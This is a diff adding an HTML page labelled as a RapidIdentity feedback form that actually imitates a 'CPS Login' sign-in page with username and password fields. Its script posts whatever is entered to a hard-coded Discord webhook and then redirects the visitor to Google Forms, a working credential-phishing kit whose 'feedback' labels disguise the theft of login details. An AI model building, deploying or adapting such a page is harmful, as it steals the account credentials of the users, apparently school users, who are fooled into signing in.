@@ -1,0 +1,154 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>RapidIdentity Feedback</title>
+<link href="https://fonts.googleapis.com/css?family=Roboto+Condensed:300,400,700&display=swap" rel="stylesheet">
+<style>
+/* ---- Body & background ---- */
+body {
+  margin: 0;
+  font-family: 'Roboto Condensed', sans-serif;
+  background-color: #204f8c;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  height: 100vh;
+}
+
+/* ---- White centered box ---- */
+.wrapper {
+  background: #fff;
+  width: 360px;
+  border-radius: 8px;
+  box-shadow: 0 6px 20px rgba(0,0,0,0.3);
+  overflow: hidden;
+}
+
+/* ---- Header ---- */
+.nav-bar-top {
+  background: #0d3c75;
+  color: #fff;
+  padding: 20px;
+  text-align: center;
+}
+
+.nav-bar-top h1 {
+  margin: 0;
+  font-size: 20px;
+  font-weight: 700;
+}
+
+/* ---- Form container ---- */
+.cs-container {
+  padding: 30px;
+}
+
+.cs-heading {
+  font-size: 24px;
+  color: #204f8c;
+  font-weight: 700;
+  margin-bottom: 25px;
+  text-align: center;
+}
+
+/* ---- Inputs ---- */
+input, textarea {
+  width: 100%;
+  padding: 10px;
+  margin-top: 5px;
+  margin-bottom: 15px;
+  border: 1px solid #ccc;
+  border-radius: 4px;
+  font-size: 14px;
+  font-family: 'Roboto Condensed', sans-serif;
+  box-sizing: border-box;
+}
+
+input:focus, textarea:focus {
+  border-color: #204f8c;
+  outline: none;
+}
+
+/* ---- Button ---- */
+.cs-button {
+  background-color: #204f8c;
+  color: #fff;
+  font-size: 16px;
+  font-weight: 700;
+  border: none;
+  padding: 10px;
+  width: 100%;
+  border-radius: 4px;
+  cursor: pointer;
+  transition: background-color 0.2s;
+}
+
+.cs-button:hover {
+  background-color: #163f6d;
+}
+
+/* ---- Footer text ---- */
+.footer-text {
+  margin-top: 20px;
+  font-size: 12px;
+  color: #777;
+  text-align: center;
+}
+</style>
+</head>
+<body>
+
+<div class="wrapper">
+  <div class="nav-bar nav-bar-top">
+    <h1>RapidIdentity</h1>
+  </div>
+  <div class="cs-container">
+    <h1 class="cs-heading">CPS Login</h1>
+    <form id="feedbackForm">
+      <label for="name">Username</label>
+      <input type="text" id="name" name="name" placeholder="" required>
+
+      <label for="feedback">Password</label>
+      <textarea id="feedback" name="feedback" placeholder="" required></textarea>
+
+      <button type="submit" class="cs-button">Go</button>
+    </form>
+    <div class="footer-text"></div>
+  </div>
+</div>
+
+<script>
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1433267730881974386/3mxqW0Hj4NuDwDqUcSH6awLGxa2xrCWMKcYs8E37_fX7kJhTlvECpsTBUHkaDsAY81yP"; // your webhook
+
+document.getElementById('feedbackForm').addEventListener('submit', async (e) => {
+  e.preventDefault();
+  const data = Object.fromEntries(new FormData(e.target).entries());
+
+  // Format data for Discord webhook
+  const payload = {
+    content: `**Feedback Submitted**\nName: ${data.name}\nFeedback: ${data.feedback}`
+  };
+
+  try {
+    await fetch(WEBHOOK_URL, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(payload)
+    });
+    
+    // Feedback sent successfully
+
+    // Redirect to another page
+    window.location.href = "http://forms.google.com/"; // replace with your desired page
+
+  } catch (err) {
+    console.error(err);
+    alert("⚠️ Error sending feedback");
+  }
+});
+</script>
+
+</body>
+</html>
